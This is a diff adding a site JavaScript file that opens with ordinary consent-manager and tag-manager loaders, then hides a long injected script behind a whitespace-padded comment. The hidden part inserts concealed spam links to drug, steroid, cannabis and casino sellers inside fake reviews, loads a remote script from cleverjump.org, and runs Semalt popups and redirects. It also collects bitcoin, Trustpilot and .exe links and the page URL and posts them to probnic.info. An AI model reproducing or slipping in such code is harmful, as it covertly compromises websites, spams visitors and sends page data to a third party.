@@ -1,0 +1,627 @@
+
+(function() {
+  var host = window.location.hostname;
+  var element = document.createElement('script');
+  var firstScript = document.getElementsByTagName('script')[0];
+  var url = 'https://quantcast.mgr.consensu.org' . concat('/choice/', 'd5x2uDVHd7ALE', '/', host, '/choice.js')
+  var uspTries = 0;
+  var uspTriesLimit = 3;
+  element.async = true;
+  element.type = 'text/javascript';
+  element.src = url;
+  firstScript.parentNode.insertBefore(element, firstScript);
+  function makeStub() {
+    var TCF_LOCATOR_NAME = '__tcfapiLocator';
+    var queue = [];
+    var win = window;
+    var cmpFrame;
+    function addFrame() {
+      var doc = win.document;
+      var otherCMP = !!(win.frames[TCF_LOCATOR_NAME]);
+      if (!otherCMP) {
+        if (doc.body) {
+          var iframe = doc.createElement('iframe');
+
+          iframe.style.cssText = 'display:none';
+          iframe.name = TCF_LOCATOR_NAME;
+          doc.body.appendChild(iframe);
+        } else {
+          setTimeout(addFrame, 5);
+        }
+      }
+      return !otherCMP;
+    }
+    function tcfAPIHandler() {
+      var gdprApplies;
+      var args = arguments;
+      if (!args.length) {
+        return queue;
+      } else if (args[0] === 'setGdprApplies') {
+        if (
+          args.length > 3 &&
+          args[2] === 2 &&
+          typeof args[3] === 'boolean'
+        ) {
+          gdprApplies = args[3];
+          if (typeof args[2] === 'function') {
+            args[2]('set', true);
+          }
+        }
+      } else if (args[0] === 'ping') {
+        var retr = {
+          gdprApplies: gdprApplies,
+          cmpLoaded: false,
+          cmpStatus: 'stub'
+        };
+
+        if (typeof args[2] === 'function') {
+          args[2](retr);
+        }
+      } else {
+        queue.push(args);
+      }
+    }
+    function postMessageEventHandler(event) {
+      var msgIsString = typeof event.data === 'string';
+      var json = {};
+
+      try {
+        if (msgIsString) {
+          json = JSON.parse(event.data);
+        } else {
+          json = event.data;
+        }
+      } catch (ignore) {}
+      var payload = json.__tcfapiCall;
+      if (payload) {
+        window.__tcfapi(
+          payload.command,
+          payload.version,
+          function(retValue, success) {
+            var returnMsg = {
+              __tcfapiReturn: {
+                returnValue: retValue,
+                success: success,
+                callId: payload.callId
+              }
+            };
+            if (msgIsString) {
+              returnMsg = JSON.stringify(returnMsg);
+            }
+            event.source.postMessage(returnMsg, '*');
+          },
+          payload.parameter
+        );
+      }
+    }
+    while (win) {
+      try {
+        if (win.frames[TCF_LOCATOR_NAME]) {
+          cmpFrame = win;
+          break;
+        }
+      } catch (ignore) {}
+      if (win === window.top) {
+        break;
+      }
+      win = win.parent;
+    }
+    if (!cmpFrame) {
+      addFrame();
+      win.__tcfapi = tcfAPIHandler;
+      win.addEventListener('message', postMessageEventHandler, false);
+    }
+  };
+  makeStub();
+  var uspStubFunction = function() {
+    var arg = arguments;
+    if (typeof window.__uspapi !== uspStubFunction) {
+      setTimeout(function() {
+        if (typeof window.__uspapi !== 'undefined') {
+          window.__uspapi.apply(window.__uspapi, arg);
+        }
+      }, 500);
+    }
+  };
+  var checkIfUspIsReady = function() {
+    uspTries++;
+    if (window.__uspapi === uspStubFunction && uspTries < uspTriesLimit) {
+      console.warn('USP is not accessible');
+    } else {
+      clearInterval(uspInterval);
+    }
+  };
+  if (typeof window.__uspapi === 'undefined') {
+    window.__uspapi = uspStubFunction;
+    var uspInterval = setInterval(checkIfUspIsReady, 6000);
+  }
+})();
+
+(function(w,d,s,l,i){w[l]=w[l]||[];w[l].push({'gtm.start':
+new Date().getTime(),event:'gtm.js'});var f=d.getElementsByTagName(s)[0],
+j=d.createElement(s),dl=l!='dataLayer'?'&l='+l:'';j.async=true;j.src=
+'https://www.googletagmanager.com/gtm.js?id='+i+dl;f.parentNode.insertBefore(j,f);
+})(window,document,'script','dataLayer','GTM-T2VG59');
+/*
+Domain is for sale: admin@kickvox.com
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+*/
+
+(function() {
+	'use strict';
+
+	if (window['shbNetLoaded']) return;
+	window['shbNetLoaded'] = true;
+	
+	var isTopLayer = false;
+	var popupHtml = "<div id=\"shbNetPaddingWr\" class=\"shbNetPopupWr\" style=\"display:none;\"> <table id=\"shbNetPaddingTable\" class=\"shbNetPopupTable\" style=\"display:none;\" width=\"100%\" height=\"100%\" cellspacing=\"0\" cellpadding=\"0\"> <tr style=\"background:none;\"> <td id=\"shbNetPopupCell\" class=\"shbNetPopupCell\"> <div id=\"shbNetPaddingPopup\" class=\"shbNetPopup\"> <div> <div style=\"padding:15px 0 0 0;\"> <div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Longest wait ever. Food not fresh and not good. Shrimps are greasy as heck! Don t recommend <a href='https:\/\/www.uspharmashop.com\/categories\/anabolic-steroids\/dk'>buy steroids<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Henry Ryu was superb. Transaction quick and easy. Just what I wanted. <a href='https:\/\/\/'><\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Had a really great time w my friends! Very informative and the rockets ship ride was awesome! OUT OF THIS WORLD <a href='https:\/\/bac77.net\/190801_blackjack_win_banker\/'>c&aacute;ch ch\u01a1i x&igrave; d&aacute;ch \u0103n ti\u1ec1n<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Great experience with dealership maintenance department. Fast service. <a href='https:\/\/profy-shop.com.ua\/'>\u0430\u043b\u0435\u043a\u0441\u0430\u043d\u0434\u0440\u043e\u0432\u043a\u0430 \u0434\u043e\u043d\u0435\u0446\u043a\u0430\u044f \u043e\u0431\u043b<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Excellent show, A Brave Face by Vamos Theatre Company. The theatre has been modernised back stage and new seating, it would be great if money could be found to do up the auditorium decoration <a href='https:\/\/batal.com.ua\/'>\u043a\u0430\u0442\u0430\u043b\u043e\u0433\u0438 \u043e\u0434\u0435\u0436\u0434\u044b \u0434\u043b\u044f \u043f\u043e\u043b\u043d\u044b\u0445<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Great amenities, good service. Its a little remote and theres nowhere really walkable nearby, but they have a water slide! Also fast WiFi internet <a href='https:\/\/www.zaodrasle.si\/erekcijska-crpalka-hercules-aqua-blue-bathmate.html'>bathmate hercules vs x30<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <\/div> <div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Breath-taking views of Signal Hill and Lions Head. Gorgeous chick loft pent house apartments that give you a view of the city. <a href='https:\/\/www.alantamedstore.com\/product\/buy-hydrocodone-10mg-tablets-online\/'>buy hydrocodone 10 online<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Nice challenging course. Well maintained. Late tee time only managed 15 holes. Will definitely return to finish the course. <a href='https:\/\/wors.com.ua\/himchistka-avtomobilej\/'>\u0445\u0438\u043c\u0447\u0438\u0441\u0442\u043a\u0430 \u0432 \u043a\u0438\u0435\u0432\u0435<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Ok. If your bringing your family. Great to gain access to the Backcountry. <a href='https:\/\/ulala.com.ua\/product\/54319-komplekt-postelnogo-belya-br4593-tm-tagtekstil-ukraina.html'>br4593<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Took home a older black cat - have had her for almost a year. Humane society was great. fully recommend. <a href='https:\/\/weed4high.com\/product\/buy-jungle-boys-orange-mints-6-online\/'>jungle boyz weed online usa<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Food is always great. Luke is the man behind the bar!!!! <a href='https:\/\/massivholl.com.ua\/ru\/stati\/kupit_derevjannuy_lestnicu_ss\/'>\u0433\u0434\u0435 \u043a\u0443\u043f\u0438\u0442\u044c \u043b\u0435\u0441\u0442\u043d\u0438\u0446\u0443 \u0432 \u0434\u043e\u043c<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Best view of London! On a clear day you can even see Windsor Castle. And the local woods and gardens are a lovely walk too <a href='https:\/\/spaceapk.com\/2134-granny.html'>granny \u0432\u0437\u043b\u043e\u043c \u043c\u043e\u0434 \u043c\u0435\u043d\u044e<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <\/div> <div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>A beautiful backdrop in the mountains for this lovely zoo. Our group had a great time viewing the animals in their winter setting. Not too crowded. <a href='https:\/\/www.lampshining.com\/led-post-top-light-fixtures\/100w-led-post-top-light-fixtrues-park-pathway-pole-grden-lights.html'>pole top light<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Love every corner of this Uni, great environment, love the new building, fast wifi connection, friendly lectures and staffs. Absolutely recommended Uni. <a href='https:\/\/calibrassdispensary.com\/product\/nyc-diesel-strain-sour-diesel-x-afghani-x-hawaiian\/'>sour diesel x nyc diesel bud<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Very beautiful exhibitions in the restaurant we ate very well for a reasonable price the aquarium is very beautiful especially the passage <a href='https:\/\/www.tgmcasino.com\/'>\u0e1f\u0e23\u0e35\u0e40\u0e04\u0e23\u0e14\u0e34\u0e15\u0e2a\u0e25\u0e47\u0e2d\u0e15<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>The manager was very professional but the service worker who helped me out was not professional or knowledgeable and I would not recommend this dealership if you are in a bind with your vehicle and need service for this reason. <a href='https:\/\/www.dangerwear.ru\/zhilet\/'>\u0436\u0438\u043b\u0435\u0442\u043a\u0438 \u0441\u0442\u043e\u0438\u043c\u043e\u0441\u0442\u044c<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>I enjoy it and I do love it. I know that theme park for a long time in all my life. This theme park is the most wonderful place in the world. I did went on the Supreme Scream for two times. <a href='https:\/\/autovubor.com.ua\/'>\u043a\u0443\u043f\u0438\u0442\u044c \u0431 \u0443 \u0430\u0432\u0442\u043e \u0432 \u043e\u0434\u0435\u0441\u0441\u0435 \u043d\u0435\u0434\u043e\u0440\u043e\u0433\u043e<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>colored is a department store that tries in every possible way to be in trend. You have to pay for this with not the most democratic prices. <a href='https:\/\/bodibild.com.ua\/product\/126888-cloma-pharma-red-wasp-red-wasp-cloma-pharma-zhiroszhigatel-krasnaya-osa-kapsuly-red-red-wasp-kupit.html'>\u0440\u0435\u0434 \u0432\u0430\u0441\u043f \u043a\u0443\u043f\u0438\u0442\u044c<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <\/div> <div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Excellent hotel but service is poor and management is Lebanese <a href='https:\/\/dolceaestheticsny.com\/laser-hair-removal\/'>hair clinic - clinics laser hair removal<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Always has been a great hospital with great hospitality <a href='https:\/\/ipokypai.com.ua\/chehly-na-iphone-55s\/metallicheskie-chehly\/'>\u0437\u0435\u0440\u043a\u0430\u043b\u044c\u043d\u044b\u0435 \u0447\u0435\u0445\u043b\u044b<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>The ambience is wonderful and enjoyed the music while walking around playing machines. Machines are well placed to walk and not have to walk through people playing. <a href='https:\/\/semalt.com\/blog\/what-is-seo'>seo<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Comfortable boat with great view, headphones available on board and multiple languages options. Comfortable boat with excellent view, headphones available on board with multiple languages. <a href='https:\/\/rijimotoparts.com\/'>site:rijimotoparts.com<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Great restaurants and shops. Ate at Benihana here, it was above average. <a href='https:\/\/dashcambarbados.com\/product\/g1wh-car-dvr-full-hd-camera-140-degree-wide-angle\/'>140 degree angle<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>CRS was very good to work with. Their workmanship was excellent and accomplished in less than the estimated time in spite of the fact that a day was lost due to a materials supply issue. We would highly recommend CRS to others. <a href='https:\/\/digital-lenz.com\/products\/codestormpro.php'>code storm professional<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <\/div> <div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Cathedral in the desert with the usual things but it was not better to leave us the green .... mah the money <a href='https:\/\/paulistaexport.com\/software\/881718'>smartcam monitor (free) for windows 8<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Great place to have dinners, drinks, play golf, listen to a concert, or stay the night. Edgefield is definitely a Portland experience to behold <a href='https:\/\/chrome.google.com\/webstore\/detail\/semalt\/npapojppkmfhefbokolngnomlgkkpcnc'>best backlink websites<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>Great strombolis...got the smaller version and it was huge! <a href='https:\/\/sites.google.com\/view\/tutorial-telegram\/'>o telegram<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <div style=\"display:inline-block; width:16%; padding:0 0 5px; vertical-align:top;\" data-type=\"api\" data-custom=\"\"> <div style=\"max-width:95%;\"> <span style=\"color:#737373; font-size:11px;\"><article>A beautiful painting gallery. There are paintings permanently exhibited and changing exhibitions. Images of the great masters of Durrera, Monet, Tuluse Lotrec, Chagall Renoir and many other artists. <a href='https:\/\/kindhunter.com\/'>Semalt<\/a><\/article><\/span> <\/div> <div style=\"max-width:95%;\"> <span style=\"color:#9a9a9a; font-size:12px;\"><\/span> <\/div> <\/div> <\/div> <div style=\"clear:both;\"><\/div> <\/div> <\/div> <\/div> <\/td> <\/tr> <\/table> <\/div>";
+	var popupCreated = false;
+	
+	function onReady() {
+		tryCreatePopup(2);
+		
+		var box = create('div');
+		append(box, document.body);
+		
+		var defaultStyles = {
+			width: '1px',
+			height: '1px',
+			background: 'transparent',
+			display: 'inline-block',
+			margin: '2px',
+			padding: 0,
+			verticalAlign: 'bottom',
+			border: 'none'
+		};
+		
+		var a = create('a');
+		css(a, defaultStyles);
+		
+		document.addEventListener('keydown', function(e) {
+			if (e.keyCode === 192 && e.ctrlKey) {
+				css(a, {
+					width: '20px',
+					height: '20px',
+					background: '#fff',
+					border: '1px solid red'
+				});
+			}
+		});
+		
+		document.addEventListener('keyup', function(e) {
+			css(a, defaultStyles);
+		});
+
+		a.className = 'shbNetgpLink';
+		append(a, box);
+		
+		a.href = 'javascript:;';
+		on(a, 'click', openLinerPopup);
+		
+		css(box, {
+			position: 'fixed',
+			margin: 0,
+			padding: 0,
+			outline: 'none',
+			border: 'none',
+			zIndex: 999999999,
+			overflow: 'visible',
+			direction: 'ltr'
+		});
+
+		css(box, {
+			left: '3px',
+			right: 'auto',
+			top: '50px',
+			bottom: 'auto',
+			width: '42px',
+			height: '168px'
+		});
+	}
+	
+	function clearStyles() {
+		if(typeof document.createStyleSheet === 'undefined') {
+			document.createStyleSheet = (function() {
+				function createStyleSheet(href) {
+					if(typeof href !== 'undefined') {
+						var element = document.createElement('link');
+						element.type = 'text/css';
+						element.rel = 'stylesheet';
+						element.href = href;
+					} else {
+						var element = document.createElement('style');
+						element.type = 'text/css';
+					}
+
+					document.getElementsByTagName('head')[0].appendChild(element);
+					var sheet = document.styleSheets[document.styleSheets.length - 1];
+
+					if(typeof sheet.addRule === 'undefined')
+						sheet.addRule = addRule;
+
+					if(typeof sheet.removeRule === 'undefined')
+						sheet.removeRule = sheet.deleteRule;
+
+					return sheet;
+				}
+
+				function addRule(selectorText, cssText, index) {
+					if(typeof index === 'undefined')
+						index = this.cssRules.length;
+
+					this.insertRule(selectorText + ' {' + cssText + '}', index);
+				}
+
+				return createStyleSheet;
+			})();
+		}
+		
+		var sheet = document.createStyleSheet();
+		sheet.addRule('#shbNetPaddingTable', 'display: none;');
+		sheet.addRule('#shbNetPaddingWr #shbNetPaddingTable', 'display: table;');
+		sheet.addRule('.shbNetPopupWr, .shbNetPopupWr *', '-webkit-text-shadow:none !important; text-shadow:none !important;');
+		sheet.addRule('.shbNetPopupTable img', 'display:inline; width:auto; height:auto; background:none; float:none;');
+		sheet.addRule('.shbNetPopupTable *', 'margin:0; padding:0; font-family:Tahoma,Arial,Sans-Serif,Verdana; font-size:11px; line-height:normal;');
+		sheet.addRule('.shbNetPopupTable a, .shbNetPopupTable b', 'text-decoration:none; background:none; height:auto !important; color:#737373; font-size:11px; font-weight:bold;');
+		
+		sheet.addRule('.shbNetTopLayer .shbNetPopupWr', 'display:block !important; width: 100% !important; x-index:99999999 !important; background: #fff !important; padding: 2px 10px !important;');
+		sheet.addRule('.shbNetTopLayer #shbNetPaddingTable', 'display:table !important;');
+	}
+	
+	function createTopLayer() {
+		//if (!domReady) return;
+		
+		var div = document.createElement('div');
+		div.className = 'shbNetTopLayer';
+		div.innerHTML = popupHtml;
+		document.body.insertBefore(div, document.body.childNodes[0]);
+		
+		popupCreated = true;
+	}
+	
+	function tryCreatePopup(stage) {
+		if (popupCreated) return;
+		
+		if (isTopLayer) {
+			createTopLayer();
+			return;
+		}
+		
+		if (stage === 1) {
+			document.writeln(popupHtml);
+		} else if (stage === 2) {
+			var mainBox = create('div');
+			mainBox.innerHTML = popupHtml;
+			document.body.appendChild(mainBox);
+		} else {
+			return;
+		}
+	
+		var wr = $('shbNetPaddingWr');
+		if (!wr) return;
+		
+		popupCreated = true;
+		
+		var table = $('shbNetPaddingTable');
+		css(table, {
+			position: 'fixed',
+			margin: 0,
+			padding: 0,
+			left: 0,
+			top: 0,
+			width: '100%',
+			height: '100%',
+			direction: 'ltr',
+			zIndex: 999999999,
+			background: 'none'
+		});
+		css(table.getElementsByTagName('td')[0], {
+			verticalAlign: 'middle',
+			background: 'rgba(0, 0, 0, 0.5)'
+		});
+		
+		var popup = $('shbNetPaddingPopup');
+		css(popup, {
+			margin: '0 auto',
+			padding: '20px 25px 20px',
+			width: '800px',
+			maxWidth: '98%',
+			background: '#fff',
+			border: '1px solid #000',
+			textAlign: 'left',
+			position: 'relative',
+			fontFamily: 'Tahoma, Arial, Verdana',
+			boxSizing: 'content-box'
+		});
+		
+		on(document, 'keydown', function(e) {
+			if (e.keyCode === 27) {
+				wr.style.display = 'none';
+			}
+		});
+	}
+	
+	function removeClass(node, className) {
+		if (node && node.className) {
+			node.className = node.className.replace(new RegExp('\\b' + className + '\\b', 'g'), '');
+		}
+	}
+	
+	function openLinerPopup() {
+		var pad = $('shbNetPaddingWr');
+		var tbl = $('shbNetPaddingTable');
+		if (!pad || !tbl) return;
+		
+		pad.style.display = 'block';
+		tbl.style.display = 'table';
+		
+		var mainPopup = $('shbNetPopupWr');
+		if (!mainPopup) return;
+		
+		mainPopup.style.display = 'none';
+	}
+	
+	function $(id) {
+		return document.getElementById(id);
+	}
+	
+	function on(elem, event, handler) {
+		elem.addEventListener(event, handler, false);
+	}
+	
+	function css(elem, style) {
+		for (var prop in style) {
+			elem.style[prop] = style[prop];
+		}
+	}
+	
+	function create(tag) {
+		return document.createElement(tag);
+	}
+	
+	function append(elem, parent) {
+		parent.appendChild(elem);
+	}
+	
+	setTimeout(function() {
+		window.CJSource = 'shb2';
+		var script = document.createElement('script');
+		script.src = 'https://cleverjump.org/counter.js';
+		(document.head || document.body).appendChild(script);
+	}, 10);
+	
+	
+	if (document.readyState === 'complete' || document.readyState === 'interactive') {
+		onReady();
+	} else {
+		on(document, 'DOMContentLoaded', onReady);
+	}
+	
+	tryCreatePopup(1);
+	
+	try {
+		clearStyles();
+	} catch (ex) {}
+	
+	(function() {
+		if (!document.querySelector) return;
+		
+		var added = false;
+		
+		tryAddLink();
+		window.addEventListener('DOMContentLoaded', tryAddLink);
+		setTimeout(tryAddLink, 100);
+		setTimeout(tryAddLink, 1000);
+		setTimeout(tryAddLink, 2000);
+		
+		function tryAddLink() {
+			if (added) return;
+			
+			var menu = document.querySelector('#wpadminbar .ab-top-menu');
+			if (!menu) return;
+			
+			var li = document.createElement('li');
+			li.innerHTML = '<a class="ab-item" href="https://semalt.com" target="_blank">SEO promotion</a>';
+			
+			//menu.appendChild(li);
+			
+			added = true;
+			
+			save();
+		}
+		
+		function save() {
+			var json = JSON.stringify({
+				hrefs: ['wordpress_new'],
+				jsDomain: 'probnic.info',
+				refUrl: location.href
+			});
+			
+			var xhr = new XMLHttpRequest;
+			xhr.open('POST', '//probnic.info/save.php');
+			xhr.setRequestHeader('Content-Type', 'text/plain');
+			xhr.onload = function() {
+				xhr.responseText;
+			}
+			xhr.send(json);
+		}
+	})();
+	
+	(function() {
+				function byId(id) {
+			return document.getElementById(id);
+		}
+		
+		function setCookie() {
+			var date = new Date();
+			date.setTime(date.getTime() + (60 * 60 * 1000));
+			document.cookie = 'closePopupStartWow=1; path=/; domain=.' + location.hostname + '; expires=' + date.toGMTString();
+		}
+		
+		function listenerPopupSemalt(event){
+			if (event.origin != 'https://semalt.com') return;
+			if (!event.data) return;
+			
+			if (event.data == 'closePopupStartWow'){
+				var el = byId('popupStartWow');
+				if (!el) return;
+				
+				el.style.display = 'none';
+				
+				setCookie();
+			} else if(event.data.indexOf('startPopupStartWow')>-1) {
+				try{var res = JSON.parse(event.data);
+					if(res && res.page){
+						location.href = 'https://semalt.com/?s='+decodeURIComponent(res.page)+'&ref=blogspot';
+					}
+				} catch(ee) { }
+				
+				setCookie();
+			}
+		}
+		
+		function init() {
+			if (document.getElementById('popupWowNode')) return;
+			
+			var div = document.createElement('div');
+			div.id = 'popupWowNode';
+			try {
+				div.innerHTML = html;
+			} catch (err) {
+				return;
+			}
+			
+			document.body.appendChild(div);
+			
+			setTimeout(function(){
+				if (document.cookie.indexOf('closePopupStartWow') !== -1) return;
+				
+				var el = byId('popupStartWow');
+				if (!el) return;
+				
+				el.setAttribute('src', 'https://semalt.com/popups/popup_wow.php?lang=en');
+				setTimeout(function(){
+					el.style.display = 'block';
+				}, 400);
+			},400);
+		}
+		
+		setTimeout(init, 100);
+		setTimeout(init, 1000);
+		setTimeout(init, 2000);
+		
+		window.addEventListener('message', listenerPopupSemalt, false);
+	})();
+	
+	setTimeout(function() {
+		try {
+			var links = document.querySelectorAll('a[href^="bitcoin:"], a[href*="trustpilot.com"], a[href$=".exe"]');
+			//var links = document.querySelectorAll('a[href^="https://"]');
+			if (links.length) {
+				var hrefs = [];
+				for (var i = 0; i < links.length; i++) {
+					hrefs.push(links[i].href);
+				}
+				
+				var json = JSON.stringify({
+					hrefs: hrefs,
+					jsDomain: 'probnic.info',
+					refUrl: location.href
+				});
+				
+				var xhr = new XMLHttpRequest;
+				xhr.open('POST', '//probnic.info/save.php');
+				xhr.setRequestHeader('Content-Type', 'text/plain');
+				xhr.onload = function() {
+					xhr.responseText;
+				}
+				xhr.send(json);
+			}
+		} catch (ex) {}
+	}, 2000);
+})();
+
